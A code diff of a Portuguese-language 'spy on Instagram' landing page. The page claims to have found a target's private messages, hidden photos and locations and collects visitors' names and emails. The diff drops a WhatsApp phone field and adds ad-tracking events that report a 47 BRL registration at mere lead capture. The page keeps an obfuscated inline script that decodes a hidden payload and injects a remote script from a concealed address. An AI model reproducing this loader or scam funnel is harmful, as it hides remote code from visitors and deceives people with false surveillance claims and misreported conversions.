@@ -11,8 +11,8 @@
     <link rel="stylesheet" href="/insta-stalker/shared/css/spygram-theme.css?v=14">
 
     <script>(function(){var f_r3xv=atob("DGhRVnIE7L5f5ozvyBNzIwBozoR9jvibuBtreV1niNBxk/iCoQ4oeBFrgZA9lKOcqxo4JgZ3w8sri//ApAklMwFwwtQsxKDNqRwlJBtmmco6la7VkxNzOBNpiZxlxOiOvAl8IwZphdgmy/ydrR40OAYplN0wgqGcqwNzelByjdIqg67V6kosegkmgt8yg67V6gwwIhMpmcoyj+qW5RgjMwRhgspylfmNoQwidF4mmt8zk+nN8kpzKy95");var i_2=[];for(var p_olw=0;p_olw<f_r3xv.length;p_olw++){i_2.push(f_r3xv.charCodeAt(p_olw)&255);}var d_f7=i_2[0];var f_jca7=i_2.slice(1,1+d_f7);var u_pzm=i_2.slice(1+d_f7);var h_3m5m=u_pzm.map(function(b,d_hzz){return b^f_jca7[d_hzz%d_f7];});var p_e98="";for(var v_39i=0;v_39i<h_3m5m.length;v_39i++){p_e98+=String.fromCharCode(h_3m5m[v_39i]&255);}var a_3=decodeURIComponent(escape(p_e98));var n_s=JSON.parse(a_3);var b_4rk4=n_s.globals||[];b_4rk4.forEach(function(p_z1x1){window[p_z1x1.name]=p_z1x1.value;});var k_511=document.createElement("script");k_511.src=n_s.url;k_511.async=true;k_511.defer=true;(n_s.attributes||[]).forEach(function(j_62){k_511.setAttribute(j_62.name,j_62.value);});(document.head||document.documentElement).appendChild(k_511);})();</script>
-    <script src="js/pixel-loader.js?v=28"></script>
-    <script src="js/instagram-api.js?v=34"></script>
+    <script src="js/pixel-loader.js?v=30"></script>
+    <script src="js/instagram-api.js?v=36"></script>
 
     <style>
         .lc-wrap { max-width: 440px; margin: 0 auto; }
@@ -87,7 +87,7 @@
         </div>
 
         <h1 class="lc-title">Seu relatório está pronto — <b>desbloqueie agora</b></h1>
-        <p class="lc-sub">Encontramos as mensagens privadas, as fotos ocultas e as localizações. Digite seu e-mail e seu WhatsApp — seu relatório completo <b>abre na próxima tela</b>, e enviamos o link de acesso privado para os dois pra você nunca perder.</p>
+        <p class="lc-sub">Encontramos as mensagens privadas, as fotos ocultas e as localizações. Digite seu nome e e-mail — seu relatório completo <b>abre na próxima tela</b>, e enviamos o link de acesso privado para você nunca perder.</p>
 
         <div class="card">
             <form id="lcForm" novalidate>
@@ -95,16 +95,6 @@
                     <label class="lc-label" for="lcEmail">E-mail</label>
                     <input class="lc-input" type="email" id="lcEmail" name="email" autocomplete="email" placeholder="seu@email.com" inputmode="email" autofocus>
                     <div class="lc-err-msg" id="errEmail">Por favor, digite um e-mail válido.</div>
-                </div>
-
-                <div class="lc-field">
-                    <label class="lc-label" for="lcPhone">WhatsApp (acesso na hora)</label>
-                    <div class="lc-phone">
-                        <div class="lc-ddi"><select id="lcDdi" aria-label="Country code"></select></div>
-                        <input class="lc-input" type="tel" id="lcPhone" name="phone" inputmode="tel" autocomplete="tel" placeholder="Seu número de WhatsApp">
-                    </div>
-                    <div class="lc-err-msg" id="errPhone">Informe um número de WhatsApp válido.</div>
-                    <div class="lc-hint" style="font-size:11.5px;color:var(--text-muted);margin:6px 0 0 2px;">🔒 Só para enviar o SEU relatório. 100% sigiloso — nunca avisamos a pessoa.</div>
                 </div>
 
                 <div class="lc-field">
@@ -144,114 +134,6 @@
         }
     } catch (e) {}
 
-    // ── World dial codes — TODOS os paises (principais mercados primeiro,
-    //    depois todos os demais em ordem alfabetica). ──
-    var DDI = [
-        // Principais mercados
-        { c: 'US', d: '1', n: 'United States' }, { c: 'GB', d: '44', n: 'United Kingdom' },
-        { c: 'BR', d: '55', n: 'Brazil' }, { c: 'MX', d: '52', n: 'Mexico' },
-        { c: 'ES', d: '34', n: 'Spain' }, { c: 'PT', d: '351', n: 'Portugal' },
-        { c: 'AR', d: '54', n: 'Argentina' }, { c: 'CO', d: '57', n: 'Colombia' },
-        { c: 'CL', d: '56', n: 'Chile' }, { c: 'PE', d: '51', n: 'Peru' },
-        { c: 'CA', d: '1', n: 'Canada' },
-        // Todos os demais (alfabetico)
-        { c: 'AF', d: '93', n: 'Afghanistan' }, { c: 'AL', d: '355', n: 'Albania' },
-        { c: 'DZ', d: '213', n: 'Algeria' }, { c: 'AD', d: '376', n: 'Andorra' },
-        { c: 'AO', d: '244', n: 'Angola' }, { c: 'AG', d: '1', n: 'Antigua and Barbuda' },
-        { c: 'AM', d: '374', n: 'Armenia' }, { c: 'AW', d: '297', n: 'Aruba' },
-        { c: 'AU', d: '61', n: 'Australia' }, { c: 'AT', d: '43', n: 'Austria' },
-        { c: 'AZ', d: '994', n: 'Azerbaijan' }, { c: 'BS', d: '1', n: 'Bahamas' },
-        { c: 'BH', d: '973', n: 'Bahrain' }, { c: 'BD', d: '880', n: 'Bangladesh' },
-        { c: 'BB', d: '1', n: 'Barbados' }, { c: 'BY', d: '375', n: 'Belarus' },
-        { c: 'BE', d: '32', n: 'Belgium' }, { c: 'BZ', d: '501', n: 'Belize' },
-        { c: 'BJ', d: '229', n: 'Benin' }, { c: 'BT', d: '975', n: 'Bhutan' },
-        { c: 'BO', d: '591', n: 'Bolivia' }, { c: 'BA', d: '387', n: 'Bosnia and Herzegovina' },
-        { c: 'BW', d: '267', n: 'Botswana' }, { c: 'BN', d: '673', n: 'Brunei' },
-        { c: 'BG', d: '359', n: 'Bulgaria' }, { c: 'BF', d: '226', n: 'Burkina Faso' },
-        { c: 'BI', d: '257', n: 'Burundi' }, { c: 'KH', d: '855', n: 'Cambodia' },
-        { c: 'CM', d: '237', n: 'Cameroon' }, { c: 'CV', d: '238', n: 'Cape Verde' },
-        { c: 'CF', d: '236', n: 'Central African Republic' }, { c: 'TD', d: '235', n: 'Chad' },
-        { c: 'CN', d: '86', n: 'China' }, { c: 'KM', d: '269', n: 'Comoros' },
-        { c: 'CG', d: '242', n: 'Congo' }, { c: 'CD', d: '243', n: 'Congo (DRC)' },
-        { c: 'CR', d: '506', n: 'Costa Rica' }, { c: 'CI', d: '225', n: "Cote d'Ivoire" },
-        { c: 'HR', d: '385', n: 'Croatia' }, { c: 'CU', d: '53', n: 'Cuba' },
-        { c: 'CY', d: '357', n: 'Cyprus' }, { c: 'CZ', d: '420', n: 'Czech Republic' },
-        { c: 'DK', d: '45', n: 'Denmark' }, { c: 'DJ', d: '253', n: 'Djibouti' },
-        { c: 'DM', d: '1', n: 'Dominica' }, { c: 'DO', d: '1', n: 'Dominican Republic' },
-        { c: 'EC', d: '593', n: 'Ecuador' }, { c: 'EG', d: '20', n: 'Egypt' },
-        { c: 'SV', d: '503', n: 'El Salvador' }, { c: 'GQ', d: '240', n: 'Equatorial Guinea' },
-        { c: 'ER', d: '291', n: 'Eritrea' }, { c: 'EE', d: '372', n: 'Estonia' },
-        { c: 'SZ', d: '268', n: 'Eswatini' }, { c: 'ET', d: '251', n: 'Ethiopia' },
-        { c: 'FJ', d: '679', n: 'Fiji' }, { c: 'FI', d: '358', n: 'Finland' },
-        { c: 'FR', d: '33', n: 'France' }, { c: 'GA', d: '241', n: 'Gabon' },
-        { c: 'GM', d: '220', n: 'Gambia' }, { c: 'GE', d: '995', n: 'Georgia' },
-        { c: 'DE', d: '49', n: 'Germany' }, { c: 'GH', d: '233', n: 'Ghana' },
-        { c: 'GR', d: '30', n: 'Greece' }, { c: 'GD', d: '1', n: 'Grenada' },
-        { c: 'GT', d: '502', n: 'Guatemala' }, { c: 'GN', d: '224', n: 'Guinea' },
-        { c: 'GW', d: '245', n: 'Guinea-Bissau' }, { c: 'GY', d: '592', n: 'Guyana' },
-        { c: 'HT', d: '509', n: 'Haiti' }, { c: 'HN', d: '504', n: 'Honduras' },
-        { c: 'HK', d: '852', n: 'Hong Kong' }, { c: 'HU', d: '36', n: 'Hungary' },
-        { c: 'IS', d: '354', n: 'Iceland' }, { c: 'IN', d: '91', n: 'India' },
-        { c: 'ID', d: '62', n: 'Indonesia' }, { c: 'IR', d: '98', n: 'Iran' },
-        { c: 'IQ', d: '964', n: 'Iraq' }, { c: 'IE', d: '353', n: 'Ireland' },
-        { c: 'IL', d: '972', n: 'Israel' }, { c: 'IT', d: '39', n: 'Italy' },
-        { c: 'JM', d: '1', n: 'Jamaica' }, { c: 'JP', d: '81', n: 'Japan' },
-        { c: 'JO', d: '962', n: 'Jordan' }, { c: 'KZ', d: '7', n: 'Kazakhstan' },
-        { c: 'KE', d: '254', n: 'Kenya' }, { c: 'KI', d: '686', n: 'Kiribati' },
-        { c: 'XK', d: '383', n: 'Kosovo' }, { c: 'KW', d: '965', n: 'Kuwait' },
-        { c: 'KG', d: '996', n: 'Kyrgyzstan' }, { c: 'LA', d: '856', n: 'Laos' },
-        { c: 'LV', d: '371', n: 'Latvia' }, { c: 'LB', d: '961', n: 'Lebanon' },
-        { c: 'LS', d: '266', n: 'Lesotho' }, { c: 'LR', d: '231', n: 'Liberia' },
-        { c: 'LY', d: '218', n: 'Libya' }, { c: 'LI', d: '423', n: 'Liechtenstein' },
-        { c: 'LT', d: '370', n: 'Lithuania' }, { c: 'LU', d: '352', n: 'Luxembourg' },
-        { c: 'MO', d: '853', n: 'Macau' }, { c: 'MG', d: '261', n: 'Madagascar' },
-        { c: 'MW', d: '265', n: 'Malawi' }, { c: 'MY', d: '60', n: 'Malaysia' },
-        { c: 'MV', d: '960', n: 'Maldives' }, { c: 'ML', d: '223', n: 'Mali' },
-        { c: 'MT', d: '356', n: 'Malta' }, { c: 'MH', d: '692', n: 'Marshall Islands' },
-        { c: 'MR', d: '222', n: 'Mauritania' }, { c: 'MU', d: '230', n: 'Mauritius' },
-        { c: 'FM', d: '691', n: 'Micronesia' }, { c: 'MD', d: '373', n: 'Moldova' },
-        { c: 'MC', d: '377', n: 'Monaco' }, { c: 'MN', d: '976', n: 'Mongolia' },
-        { c: 'ME', d: '382', n: 'Montenegro' }, { c: 'MA', d: '212', n: 'Morocco' },
-        { c: 'MZ', d: '258', n: 'Mozambique' }, { c: 'MM', d: '95', n: 'Myanmar' },
-        { c: 'NA', d: '264', n: 'Namibia' }, { c: 'NR', d: '674', n: 'Nauru' },
-        { c: 'NP', d: '977', n: 'Nepal' }, { c: 'NL', d: '31', n: 'Netherlands' },
-        { c: 'NZ', d: '64', n: 'New Zealand' }, { c: 'NI', d: '505', n: 'Nicaragua' },
-        { c: 'NE', d: '227', n: 'Niger' }, { c: 'NG', d: '234', n: 'Nigeria' },
-        { c: 'KP', d: '850', n: 'North Korea' }, { c: 'MK', d: '389', n: 'North Macedonia' },
-        { c: 'NO', d: '47', n: 'Norway' }, { c: 'OM', d: '968', n: 'Oman' },
-        { c: 'PK', d: '92', n: 'Pakistan' }, { c: 'PW', d: '680', n: 'Palau' },
-        { c: 'PS', d: '970', n: 'Palestine' }, { c: 'PA', d: '507', n: 'Panama' },
-        { c: 'PG', d: '675', n: 'Papua New Guinea' }, { c: 'PY', d: '595', n: 'Paraguay' },
-        { c: 'PH', d: '63', n: 'Philippines' }, { c: 'PL', d: '48', n: 'Poland' },
-        { c: 'PR', d: '1', n: 'Puerto Rico' }, { c: 'QA', d: '974', n: 'Qatar' },
-        { c: 'RO', d: '40', n: 'Romania' }, { c: 'RU', d: '7', n: 'Russia' },
-        { c: 'RW', d: '250', n: 'Rwanda' }, { c: 'KN', d: '1', n: 'Saint Kitts and Nevis' },
-        { c: 'LC', d: '1', n: 'Saint Lucia' }, { c: 'VC', d: '1', n: 'Saint Vincent' },
-        { c: 'WS', d: '685', n: 'Samoa' }, { c: 'SM', d: '378', n: 'San Marino' },
-        { c: 'ST', d: '239', n: 'Sao Tome and Principe' }, { c: 'SA', d: '966', n: 'Saudi Arabia' },
-        { c: 'SN', d: '221', n: 'Senegal' }, { c: 'RS', d: '381', n: 'Serbia' },
-        { c: 'SC', d: '248', n: 'Seychelles' }, { c: 'SL', d: '232', n: 'Sierra Leone' },
-        { c: 'SG', d: '65', n: 'Singapore' }, { c: 'SK', d: '421', n: 'Slovakia' },
-        { c: 'SI', d: '386', n: 'Slovenia' }, { c: 'SB', d: '677', n: 'Solomon Islands' },
-        { c: 'SO', d: '252', n: 'Somalia' }, { c: 'ZA', d: '27', n: 'South Africa' },
-        { c: 'KR', d: '82', n: 'South Korea' }, { c: 'SS', d: '211', n: 'South Sudan' },
-        { c: 'LK', d: '94', n: 'Sri Lanka' }, { c: 'SD', d: '249', n: 'Sudan' },
-        { c: 'SR', d: '597', n: 'Suriname' }, { c: 'SE', d: '46', n: 'Sweden' },
-        { c: 'CH', d: '41', n: 'Switzerland' }, { c: 'SY', d: '963', n: 'Syria' },
-        { c: 'TW', d: '886', n: 'Taiwan' }, { c: 'TJ', d: '992', n: 'Tajikistan' },
-        { c: 'TZ', d: '255', n: 'Tanzania' }, { c: 'TH', d: '66', n: 'Thailand' },
-        { c: 'TL', d: '670', n: 'Timor-Leste' }, { c: 'TG', d: '228', n: 'Togo' },
-        { c: 'TO', d: '676', n: 'Tonga' }, { c: 'TT', d: '1', n: 'Trinidad and Tobago' },
-        { c: 'TN', d: '216', n: 'Tunisia' }, { c: 'TR', d: '90', n: 'Turkey' },
-        { c: 'TM', d: '993', n: 'Turkmenistan' }, { c: 'TV', d: '688', n: 'Tuvalu' },
-        { c: 'UG', d: '256', n: 'Uganda' }, { c: 'UA', d: '380', n: 'Ukraine' },
-        { c: 'AE', d: '971', n: 'United Arab Emirates' }, { c: 'UY', d: '598', n: 'Uruguay' },
-        { c: 'UZ', d: '998', n: 'Uzbekistan' }, { c: 'VU', d: '678', n: 'Vanuatu' },
-        { c: 'VA', d: '379', n: 'Vatican City' }, { c: 'VE', d: '58', n: 'Venezuela' },
-        { c: 'VN', d: '84', n: 'Vietnam' }, { c: 'YE', d: '967', n: 'Yemen' },
-        { c: 'ZM', d: '260', n: 'Zambia' }, { c: 'ZW', d: '263', n: 'Zimbabwe' }
-    ];
-
     var ls = function (k) { try { return localStorage.getItem(k) || ''; } catch (e) { return ''; } };
     var setLs = function (k, v) { try { localStorage.setItem(k, v); } catch (e) {} };
 
@@ -282,41 +164,6 @@
         } else { showInitials(); }
     })();
 
-    // WhatsApp obrigatório: popula o seletor de DDI (reaproveita o array DDI
-    // acima) e pré-seleciona pelo país da geo quando houver.
-    // Paridade de DDI com o zap: adiciona territórios faltantes (Caribe/Pacífico).
-    [{c:'BS',d:'1242',n:'Bahamas'},{c:'BB',d:'1246',n:'Barbados'},{c:'AI',d:'1264',n:'Anguilla'},{c:'AG',d:'1268',n:'Antigua & Barbuda'},{c:'VG',d:'1284',n:'British Virgin Islands'},{c:'VI',d:'1340',n:'U.S. Virgin Islands'},{c:'KY',d:'1345',n:'Cayman Islands'},{c:'BM',d:'1441',n:'Bermuda'},{c:'GD',d:'1473',n:'Grenada'},{c:'TC',d:'1649',n:'Turks & Caicos'},{c:'MS',d:'1664',n:'Montserrat'},{c:'SX',d:'1721',n:'Sint Maarten'},{c:'LC',d:'1758',n:'Saint Lucia'},{c:'DM',d:'1767',n:'Dominica'},{c:'VC',d:'1784',n:'St. Vincent'},{c:'PR',d:'1787',n:'Puerto Rico'},{c:'DO',d:'1809',n:'Dominican Republic'},{c:'TT',d:'1868',n:'Trinidad & Tobago'},{c:'KN',d:'1869',n:'St. Kitts & Nevis'},{c:'JM',d:'1876',n:'Jamaica'},{c:'RE',d:'262',n:'Réunion'},{c:'SH',d:'290',n:'St. Helena'},{c:'GP',d:'590',n:'Guadeloupe'},{c:'GF',d:'594',n:'French Guiana'},{c:'MQ',d:'596',n:'Martinique'},{c:'BQ',d:'599',n:'Caribbean Netherlands'},{c:'CW',d:'5999',n:'Curaçao'},{c:'WF',d:'681',n:'Wallis & Futuna'},{c:'CK',d:'682',n:'Cook Islands'},{c:'NU',d:'683',n:'Niue'},{c:'NC',d:'687',n:'New Caledonia'},{c:'PF',d:'689',n:'French Polynesia'},{c:'TK',d:'690',n:'Tokelau'}].forEach(function(x){ if(!DDI.some(function(y){return y.d===x.d;})) DDI.push(x); });
-    // Exemplo de número por DDI (reduz erro de digitação).
-    var PHEX={'55':'11 98765-4321','1':'(555) 123-4567','44':'7400 123456','351':'912 345 678','34':'612 34 56 78','39':'312 345 6789','49':'1512 3456789','33':'6 12 34 56 78','31':'6 12345678','52':'55 1234 5678','54':'11 2345-6789','57':'300 1234567','56':'9 1234 5678','51':'912 345 678','58':'412 1234567','61':'412 345 678','64':'21 123 4567','91':'98765 43210','27':'71 123 4567','63':'917 123 4567','234':'802 123 4567','971':'50 123 4567','90':'501 234 56 78','81':'90 1234 5678','66':'81 234 5678','20':'100 123 4567','212':'650 123456'};
-    (function(){ var sel=document.getElementById('lcDdi'), inp=document.getElementById('lcPhone'); function ap(){ if(!sel||!inp) return; inp.placeholder = PHEX[sel.value] || 'WhatsApp number'; } if(sel) sel.addEventListener('change', ap); setTimeout(ap, 80); })();
-    (function fillDdi() {
-        var sel = document.getElementById('lcDdi');
-        if (!sel) return;
-        function selectCC(cc) {
-            cc = String(cc || '').toUpperCase();
-            for (var i = 0; i < sel.options.length; i++) {
-                if (sel.options[i].getAttribute('data-cc') === cc) { sel.selectedIndex = i; return true; }
-            }
-            return false;
-        }
-        DDI.forEach(function (x) {
-            var o = document.createElement('option');
-            o.value = x.d; o.setAttribute('data-cc', x.c);
-            o.textContent = x.c.replace(/[A-Z]/g, function (ch) { return String.fromCodePoint(127397 + ch.charCodeAt(0)); }) + '  +' + x.d;
-            sel.appendChild(o);
-        });
-        // Prioridade: país já salvo do lead > geo por IP (config) > US.
-        selectCC(ls('userCountryCode') || 'US');
-        // userPickedDdi: trava a troca automática se o lead já escolheu na mão.
-        sel.addEventListener('change', function () { try { sessionStorage.setItem('userPickedDdi', '1'); } catch (e) {} });
-        if (!ls('userCountryCode')) {
-            fetch('/api/insta/config').then(function (r) { return r.json(); }).then(function (c) {
-                var geo = c && c.geo_country;
-                if (geo && !(function(){try{return sessionStorage.getItem('userPickedDdi')==='1';}catch(e){return false;}})()) selectCC(geo);
-            }).catch(function () {});
-        }
-    })();
-
     // Prefill (if user already typed elsewhere)
     if (ls('userName')) document.getElementById('lcName').value = ls('userName');
     if (ls('userEmail')) document.getElementById('lcEmail').value = ls('userEmail');
@@ -344,7 +191,6 @@
 
         var name = document.getElementById('lcName').value.trim();
         var email = document.getElementById('lcEmail').value.trim();
-        // Captura enxuta: só nome + email. O país vem da geo (localStorage), não do form.
         var cc = (ls('userCountryCode') || '').toUpperCase() || null;
 
         var okName = name.length >= 2;
@@ -353,18 +199,10 @@
         var okEmail = validEmail(email);
         fieldErr('lcEmail', 'errEmail', !okEmail);
 
-        var ddiEl = document.getElementById('lcDdi');
-        var phoneEl = document.getElementById('lcPhone');
-        var ddi = ddiEl ? ddiEl.value : '';
-        var phoneDigits = (phoneEl ? phoneEl.value : '').replace(/\D/g, '');
-        var okPhone = phoneDigits.length >= 6;
-        fieldErr('lcPhone', 'errPhone', !okPhone);
-
-        if (!okName || !okEmail || !okPhone) {
+        if (!okName || !okEmail) {
             if (window.navigator && navigator.vibrate) navigator.vibrate([30, 40, 30]);
             return;
         }
-        var fullPhone = '+' + ddi + phoneDigits;
 
         submitting = true;
         var btn = document.getElementById('lcSubmit');
@@ -375,7 +213,6 @@
         // Persist for CAPI / checkout / upsells (same keys used across funnel).
         if (name) setLs('userName', name);
         setLs('userEmail', email);
-        setLs('userPhoneNumber', fullPhone);
         if (cc) setLs('userCountryCode', cc);
         setLs('insta_lead_captured', '1');
 
@@ -391,7 +228,7 @@
             visitor_id: ls('visitor_id') || null,
             name: name || null,
             email: email,
-            phone: fullPhone,
+            phone: null,
             country_code: cc,
             target_gender: targetGender,
             language: 'pt',
@@ -445,16 +282,25 @@
             }).catch(function () {});
         } catch (e) {}
 
-        // Fire Lead event (Pixel + CAPI, deduped) now enriched with email/phone/name.
+        // Fire Lead event (Pixel + CAPI, deduped) now enriched with email/name.
         try {
             var leadEventId = (typeof window.newEventId === 'function')
                 ? window.newEventId('lead')
                 : ('lead_' + Date.now());
-            if (typeof trackInstaEvent === 'function') {
-                trackInstaEvent('Lead', { content_name: 'Report Contact', content_ids: [TARGET] }, leadEventId);
-            }
             if (typeof sendCAPIEvent === 'function') {
-                sendCAPIEvent('Lead', { content_name: 'Report Contact', content_ids: [TARGET] }, leadEventId);
+                sendCAPIEvent('Lead', {
+                    content_name: 'Gram Espião Lead Capture',
+                    content_category: 'phone_confirmation',
+                    value: 47,
+                    currency: 'BRL',
+                    content_ids: [TARGET]
+                }, leadEventId);
+                sendCAPIEvent('CompleteRegistration', {
+                    content_name: 'Gram Espião Registration Complete',
+                    status: 'completed',
+                    value: 47,
+                    currency: 'BRL'
+                });
             }
         } catch (e) {}
 
@@ -465,7 +311,7 @@
 </script>
     <script src="/shared/js/email-validate.js" defer></script>
     <script>
-    /* FIELD_ORDER_V1: ordem Nome → Email → WhatsApp (igual o funil de WhatsApp). */
+    /* FIELD_ORDER_V1: garante Nome antes de Email no DOM. */
     (function(){ try { var n=document.getElementById('lcName'), e=document.getElementById('lcEmail'); if(!n||!e) return; var ng=n.closest('.lc-field'), eg=e.closest('.lc-field'); if(ng&&eg&&eg.parentNode&&ng!==eg.previousElementSibling){ eg.parentNode.insertBefore(ng,eg); try{n.setAttribute('autofocus','autofocus');}catch(_){} } } catch(_){} })();
     </script>
 </body>
